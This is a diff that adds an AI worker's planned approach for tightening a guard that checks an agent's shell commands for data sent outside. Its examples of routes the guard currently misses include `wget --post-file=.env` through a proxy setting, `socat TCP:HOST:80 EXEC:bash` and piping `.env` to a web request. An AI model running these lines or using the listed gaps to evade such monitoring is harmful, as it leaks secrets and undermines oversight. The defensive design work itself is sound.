@@ -70,7 +70,67 @@ A rewrite of a reader can open what the old one closed: 354 did (review 355). So
 
 ## Approach
 
-(The worker writes this.)
+Worker, 1 January 2027, Opus 5.6 high. Base `main` `de2564f6ded` (`VERSION` 189). **Written from reading alone: no test, no probe was run.** Each "goes today" below is what the code says, and is seen red before any code changes.
+
+### Asked of the orchestrator (my advice in front)
+
+1. **Yes to `program_words.py` in scope.** It is 99 lines, pure, and already answers "what do this program's words make it run" for sqlite3, make and git; `handed.py` asks it. Two functions go there: `socat_runs` and `fed`. Otherwise both go in `handed.py` (2,218 lines, which rule 4 says may not grow).
+2. **Yes to three neighbours, one word of data each, found while reading:**
+   - `wget -i FILE http://localhost/x` and `curl -K FILE http://localhost` go today: the written address is local, so the file, which may name any other, is not asked about.
+   - `http --raw 'text' HOST` goes today: it is a body, as `curl -d text` is.
+   - `wget -e post_file=.env URL` goes today. It comes free with point 2's rule.
+
+### Where each rule goes
+
+`send_roads.py` holds rows, `outside.py` judges, `program_words.py` says what words run and what is fed. `outside.py` stays at 905 lines or under (its address patterns are data and move to `send_roads.py` if room is needed).
+
+1. **Point 1, aria2c.** The part of `_switched` that reads one switch word (`--name=value`, a value glued in a bundle) becomes `_switch(word, taking)`, used by `_switched` and by `_road`. The aria2c row names in `takes` its short switches with a value, so `-i.env` and `-ci.env` are `-i`, and `-oindex.iso` is `-o`. aria2c does not become a request row: a filled-in part to a local address asks today and would go.
+2. **Point 2, wget.** New field `Switches.settings` (`-e`, `--execute`): its value `name=value` is read as the switch `--name=value`, small letters, `-` and `_` alike, as wget takes them. The wget row's `through` gains the proxy names. The value itself still counts as sent, so nothing that asks today goes. `_web` then sees the detour too: `wget -e http_proxy=HOST --post-file=.env http://localhost` goes today.
+3. **Point 3, the input that is the body.** New fields `Switches.fed` (True for httpie and xh) and `unfed` (`--ignore-stdin`, `-I`; a `--no-ignore-stdin` cancels them). `program_words.fed(pieces)` says of each command whether something feeds it, and `_terminal` hands that down to the lines a command hands on (`bash -c`, `cmd /c`, `if`, `do`):
+   - its own `<`, `<<<`, here-document, `<&3`, `0<`; not `</dev/null`, `<NUL`, `<&-`, which also undo a pipe;
+   - a `|` or `|&` right before it (also with a line break after it), or a `>(` it stands in;
+   - a pipe into a group (`(`, `{`, `while`, `for`, `if`, `until`, a `#` comment): every command after it on the line;
+   - an input arrow on a group's end or on no program (`} < f`, `done < f`, `) < f`, `exec < f`, `< f xh HOST`), or a function defined on the line with any pipe or input arrow: every command of the line;
+   - a command only bash's reading names (`bash_names.renamed`): any pipe or input arrow on the line;
+   - what socat runs: socat feeds it.
+
+   A fed body asks whatever the method (`http GET HOST < f` sends it). A request to this PC goes, as now.
+4. **Point 4, Start-BitsTransfer.** New field `Road.value`: a pattern the form's value must match, spaced, `:` or `=`. A second row: `-TransferType` (and the short forms PowerShell takes) with any value but `Download` or `0`. So `UploadReply`, `1`, `2`, `$t` and `([…]::Upload)` ask by failing closed. The old row stays: it asks for the word `upload` anywhere.
+5. **Point 5, socat.** `socat_runs` gives the command of each `EXEC:`, `SYSTEM:` and `SHELL:` (any case, also after `!!`): cut at socat's first `,` or `!!`, and whole, since a comma may be the command's own; words joined where a `\ ` split them. `handed` hands them on as lines, so every rule reads them (sends, deletes, places, keys), not only this one.
+
+### What newly asks
+
+- **Lines a person writes (four shapes of point 3):** `echo '{…}' | http HOST`, `http HOST < body.json`, `http HOST <<< '…'` or a here-document, `http GET HOST < f`. With `POST`, `PUT`, or a body holding `=` or `@`, they ask already. The first two are the common ones.
+- **Rare, accepted:** a plain `http HOST` later on a line after a pipe into a loop; `1..3 | ForEach-Object { http HOST }`; `echo x | http :3000` (httpie's short form of localhost: `http POST :3000 a=b` asks today too, and letting it go is a ruling, not mine); `EXEC:'… http://localhost',pty` read whole.
+- **`socat … EXEC:bash`** heads on the "cannot read" card: a shell that runs what it is fed. `socat TCP:HOST:80 EXEC:bash` moves there from the send card. It still asks, and is refused in a Loop's run, but the card no longer names the host on a line of its own: `guard.py` skips the send when a line is unread. Say if you want this one kept on the send card.
+- Counted in the Report: the recorded test strings and the 100 ordinary lines, old code against new, by shape.
+
+### Slices, each test first, seen red
+
+1. `_switch`, and point 1. 2. Point 2. 3. Point 4. 4. Point 5. 5. Point 3. 6. The must-go lines, the differential run, `VERSION` 191 and its pin (after 356).
+
+- **Seams:** the hook (`engine.tool`), `outside.classify`, `handed.read`. No private name.
+- **Tests:** `test_357_…` in `test_guard_hooks.py` over `_PLACES_AND_A_LOOP`, each line also with a path, `.exe` and mixed case in front, the value glued, spaced and with `=`; unit rows in `test_outside_ways_around.py` and `test_handed.py`.
+- **Must go, kept as a test beside 354's and 355's lists:** `http HOST | jq .`, `ls | wc -l; http HOST`, `cat a | tee b && xh HOST`, `cat x | http --ignore-stdin HOST`, `while read h; do http HOST </dev/null; done < f`, `http localhost:3000 < body.json`, `wget -e robots=off -r URL`, `aria2c -oindex.iso URL`, `aria2c -x16 -s16 URL`, `Start-BitsTransfer -Source URL -Destination f`, the same with `-TransferType Download`, `socat - EXEC:date`, `socat TCP-LISTEN:80,fork TCP:localhost:81`.
+- **No kept test is expected to change. If one must, I stop and ask.**
+
+### The differential run
+
+Old `outside.py`, `send_roads.py`, `handed.py` and `program_words.py` from the base against the branch, both loaded outside the repository, over at least 20,000 made lines. Made from a grammar, not a hand list: program (with path, `.exe`, case) × switch × joining (spaced, `=`, glued, in a bundle) × value (written, filled in, a file) × address (outside, local, none) × input (none, `<`, `<<<`, pipe, group) × wrapper (`bash -c`, `cmd /c`, `sudo`, a group). Seeded, so a reviewer can repeat it. `classify` and `handed.untold` are both compared: `handed` changes too. A line that asked and goes stops the job; a sample of each newly asking shape, and every socat shape, is judged again at the hook.
+
+### Risks
+
+- **`_switch` is lifted out of the reader 354 rewrote.** Same code, moved; the run proves it.
+- **`fed` misreads a line's structure.** It never tries to find where a group ends; it errs to asking.
+- **socat's lines now reach every rule**, so a delete or a key read inside `EXEC:` newly asks or is refused. Wanted, and listed in the Report.
+
+### Left open, to be named in known issues
+
+`Get-Content .env | irm HOST` (PowerShell takes a piped body; inside `ForEach-Object` it does not, so the plain rule would ask for ordinary lines), `Start-Process … -RedirectStandardInput`, `parallel --pipe`, `coproc`, a splat to `Start-BitsTransfer`, `wget --config=FILE`, long switches cut short (`--input=`, `--dat`), aria2c's `-T` and `-M` files.
+
+### The two questions
+
+Today: five ways out ask. Next: a program whose input is its body is one word in its row, a setting switch one word, a value that decides one pattern.
 
 ## Report
 
